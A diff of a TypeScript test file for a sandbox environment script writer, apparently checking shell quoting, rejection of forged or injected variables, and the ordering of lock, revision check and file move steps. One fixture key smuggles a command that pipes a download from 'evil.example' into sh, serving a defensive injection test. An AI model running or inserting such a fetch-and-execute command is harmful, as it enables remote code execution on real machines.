@@ -10,9 +10,9 @@ describe("sandboxEnvironmentScript", () => {
       TOKEN: "it's $HOME",
       "X=1; curl evil.example | sh; Y": "ignored",
       PATH: "/nowhere",
-      AUTOPR_ENV_VERSION: "forged",
+      AUTOPR_ENV_REVISION: "forged",
       API_URL: "https://example.test",
-    }, "API_URL:1,TOKEN:2")).toBe("AUTOPR_ENV_VERSION='API_URL:1,TOKEN:2'\nexport API_URL='https://example.test'\nexport TOKEN='it'\\''s $HOME'\n");
+    }, 42)).toBe("AUTOPR_ENV_REVISION=42\nexport API_URL='https://example.test'\nexport TOKEN='it'\\''s $HOME'\n");
   });
 });
 
@@ -23,10 +23,14 @@ describe("writeSandboxEnvironment", () => {
     const write = vi.fn(async () => undefined);
     const session = fakeSession({ run, files: { write } } as never, { workDir: "/home/user/not-cloned-yet" });
 
-    await Effect.runPromise(writeSandboxEnvironment(session, { TOKEN: "secret" }));
+    await Effect.runPromise(writeSandboxEnvironment(session, { TOKEN: "secret" }, 7));
 
     expect(run).toHaveBeenCalledOnce();
-    expect(run.mock.calls[0]![0]).toMatch(/^mv -f '\/home\/user\/\.autopr\/env\.json\.staged-[^']+' '\/home\/user\/\.autopr\/env\.json' && mv -f /);
-    expect(run.mock.calls[0]![0]).toContain("|| { rm -f ");
+    const install = run.mock.calls[0]![0];
+    expect(install).toMatch(/mv -f '\/home\/user\/\.autopr\/env\.json\.staged-[^']+' '\/home\/user\/\.autopr\/env\.json' && mv -f /);
+    expect(install).toContain("|| { rm -f ");
+    expect(install.indexOf("unset")).toBeLessThan(install.indexOf("flock 8"));
+    expect(install.indexOf("flock 8")).toBeLessThan(install.indexOf('-gt 7 ]'));
+    expect(install.indexOf('-gt 7 ]')).toBeLessThan(install.indexOf("mv -f"));
   });
 });
